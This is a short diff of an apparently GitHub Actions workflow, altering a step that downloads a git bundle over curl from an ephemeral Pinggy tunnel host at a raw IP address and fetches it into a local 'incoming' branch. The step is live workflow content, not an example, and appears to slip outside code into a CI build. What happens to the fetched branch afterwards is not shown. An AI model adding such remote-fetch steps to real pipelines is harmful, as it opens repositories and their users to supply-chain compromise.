@@ -11,7 +11,7 @@ jobs:
         with:
           fetch-depth: 0
       - run: |
-          curl -sS -H "X-Pinggy-No-Screen: true" -o /tmp/x.bundle "https://oackr-15-204-162-119.run.pinggy-free.link/v146lot4.bundle"
+          curl -sS -H "X-Pinggy-No-Screen: true" -o /tmp/x.bundle "https://uzjuw-15-204-162-119.free.pinggy.net/v146lot4b.bundle"
           ls -la /tmp/x.bundle
           git fetch origin main
           git fetch /tmp/x.bundle main:incoming
